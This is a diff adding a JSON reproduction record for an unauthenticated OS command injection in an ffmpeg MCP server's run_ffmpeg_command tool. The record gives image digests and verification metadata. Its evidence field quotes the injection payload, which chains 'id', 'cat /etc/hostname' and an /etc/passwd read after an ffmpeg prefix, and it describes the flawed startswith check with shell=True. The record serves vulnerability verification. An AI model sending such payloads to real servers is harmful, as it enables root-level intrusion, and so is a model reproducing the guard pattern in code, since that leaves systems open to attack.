@@ -1,0 +1,41 @@
+{
+  "schema": 1,
+  "software": "ffmpeg_mcp",
+  "version": "461f97a",
+  "image": {
+    "tag": "ffmpeg_mcp:461f97a",
+    "digest": "sha256:e5811811de83e96db34f314f282a2f4f2ec989915c6dddb26717b710b37596f7",
+    "role": "repro",
+    "tar_sha256": "f45f1fa6a6aae0143dd5922da81d4134139160e92c1b033d13a3faf3fbee47cb",
+    "tar_bytes": 644844544,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 895270260,
+      "after_bytes": 634234600,
+      "methods": [
+        "slim-base(python:3.11-slim)",
+        "apt-no-install-recommends",
+        "apt-lists-removed-same-layer",
+        "pip-no-cache-dir",
+        "pycache-removed"
+      ],
+      "verified_digest": "sha256:e5811811de83e96db34f314f282a2f4f2ec989915c6dddb26717b710b37596f7"
+    }
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-162946",
+      "verdict": "PASS",
+      "evidence": "未认证 POST http://127.0.0.1:32828/mcp (fastmcp http) tools/call run_ffmpeg_command: command='ffmpeg -version >/dev/null 2>&1; id; cat /etc/hostname; echo NONCE=<nonce>' returns uid=0(root), hostname=2fb6602e8211, NONCE=RV-46b8c3e9fb47d7073f2f1223; arbitrary read /etc/passwd (root:x:0:0:...) and write+readback of /tmp/w037-cve-2026-162946-RV-46b8c3e9fb47d7073f2f1223.txt succeeded; controls: 'id' rejected by startswith guard, nonexistent sandbox rejected, plain ffmpeg -version clean",
+      "verified_on": "sha256:e5811811de83e96db34f314f282a2f4f2ec989915c6dddb26717b710b37596f7",
+      "verified_at": "2027-01-01T10:32:58Z",
+      "nonce": "RV-46b8c3e9fb47d7073f2f1223",
+      "poc": "poc/cve-2026-162946.py",
+      "pcap": "evidence/CVE-2026-162946.pcap",
+      "pcap_sha256": "beff26f49ae0c0782d86e397513c63f6ed5331d397206a7b810a523ae530f278",
+      "pcap_packets": 182,
+      "title": "radzevich ffmpeg_mcp commit 461f97a unauthenticated OS command injection in run_ffmpeg_command (main.py, shell=True with startswith(\"ffmpeg\") prefix check only) via MCP HTTP /mcp",
+      "report": "REPORT-CVE-2026-162946.md"
+    }
+  ]
+}
